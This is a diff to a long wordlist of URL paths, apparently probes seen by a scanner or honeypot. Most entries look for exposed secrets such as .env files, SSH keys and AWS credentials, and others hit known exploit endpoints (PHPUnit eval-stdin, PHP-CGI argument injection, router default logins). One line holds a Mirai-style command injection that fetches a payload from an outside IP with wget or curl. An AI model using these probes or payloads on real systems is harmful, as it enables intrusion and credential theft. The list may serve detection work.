@@ -42,9 +42,9 @@ admin/.env
 mcp/
 sse
 security.txt
+sitemap.xml
 config.js
 site/.env
-sitemap.xml
 www/.env
 core/.env
 .env.testing
@@ -65,11 +65,11 @@ database.sql
 env
 settings.py
 .svn/entries
+geoserver/web/
 old/.env
 .env.orig
 database.yml
 dump.sql
-geoserver/web/
 settings/.env
 backup.sql
 client/.env
@@ -264,12 +264,12 @@ login.html
 owa/auth/logon.aspx
 .svn/wc.db
 Dr0v
+vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 wp-config.php.save
 .env.dev.local
 .ssh/id_rsa
 configuration.php
 index.html
-vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 version
 .env.config
 .env.swp
@@ -315,7 +315,11 @@ cgi-bin/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%
 containers/json
 docker/.env
 index.php?%25ADd+allow_url_include%3D1+%25ADd+auto_prepend_file%3Dphp://input
+laravel/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
+lib/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 sra_{BA195980-CD49-458b-9E23-C84EE0ADCD75}/
+yii/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
+zend/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 .docker/.env
 .docker/config.json
 .env.sandbox
@@ -323,13 +327,9 @@ sra_{BA195980-CD49-458b-9E23-C84EE0ADCD75}/
 config/master.key
 configuration/.env
 evox/about
-laravel/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
-lib/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 settings.php
 sftp-config.json
 ws
-yii/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
-zend/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 .env.txt
 ?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input
 hello.world?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input
@@ -421,6 +421,7 @@ secrets.py
 www.zip
 .ssh/id_ed25519
 Gemfile.lock
+GponForm/diag_Form?images/
 api/.env.local
 backend/.env.local
 config/config.php
@@ -429,7 +430,6 @@ deploy/.env
 terraform.tfstate.backup
 .env.yml
 .ssh/authorized_keys
-GponForm/diag_Form?images/
 abc6
 abc8
 admin
@@ -442,6 +442,7 @@ wp-content/.env
 .env_1
 .ftpconfig
 .netrc
+HNAP1/
 abc7
 admin/login.asp
 config.php~
@@ -454,7 +455,6 @@ shared/.env
 web/.env.local
 .env.docker
 .env_old
-HNAP1/
 auth.html
 compose/.env
 config.php.old
@@ -810,6 +810,7 @@ boaform/admin/formLogin?username=admin&psd=admin
 boaform/admin/formLogin?username=adminisp&psd=adminisp
 build.gradle
 cdn-cgi/trace
+cgi-bin/cstecgi.cgi
 compose.yml
 config.xml
 config/mail.php
@@ -878,6 +879,8 @@ aws.env.json
 aws/.env
 aws/s3/env.env
 aws/ses/smtp.env
+cgi-bin/luci/rpc/auth
+cgi-bin/prog.cgi
 config.dev.json
 config.development.json
 config.prod.json
@@ -1221,7 +1224,6 @@ c/login
 cdw-backend/.env
 cert.pem
 cf_scripts/scripts/ajax/ckeditor/ckeditor.js
-cgi-bin/cstecgi.cgi
 cgi-bin/info.cgi
 cgi-bin/luci/;stok=/locale?form=country&operation=write&country=$(echo%20MIRAI_%24%28echo%20RS%29_18fbd45a46c90e0e%3B%20busybox%20wget%20-qO-%20http%3A%2F%2F43.228.157.59%3A38243%2FCB_18fbd45a46c922ff%20%7C%7C%20wget%20-qO-%20http%3A%2F%2F43.228.157.59%3A38243%2FCB_18fbd45a46c922ff%20%7C%7C%20curl%20-s%20http%3A%2F%2F43.228.157.59%3A38243%2FCB_18fbd45a46c922ff)
 cgi-bin/param.cgi?get_device_conf
@@ -1264,6 +1266,7 @@ django_project_path/.env
 dniapi/userInfos
 docker-compose.production.yml
 docker-node-mongo-redis/.env
+druid/indexer/v1/sampler
 dump.tar.gz
 ecommerce/.env
 elmah.axd
@@ -1491,6 +1494,7 @@ xml
 xml/info.xml
 xmldata?item=all
 zabbix/favicon.ico
+ztp/cgi-bin/handler
 ~/.aws/config
 ~/.aws/credentials
 ~/.boto
@@ -1678,9 +1682,7 @@ boxes/oracle-vagrant-boxes/OLCNE/.env
 buildspec.yml
 cardea/backend/.env
 cdn/.env
-cgi-bin/luci/rpc/auth
 cgi-bin/phpinfo.php
-cgi-bin/prog.cgi
 ch2-mytodo/.env
 ch8-mytodo/.env
 ch8a-mytodo/.env
@@ -1808,6 +1810,7 @@ gemini.json
 gitlab-ci/.env
 global.asa
 go.mod
+goform/setUsbUnload
 google-ai.json
 google/service-account.json
 havoc/
@@ -2122,4 +2125,3 @@ www/.env.swp
 www/.env.test
 www/.env.uat
 xx-final/vue-heroes/.env
-ztp/cgi-bin/handler
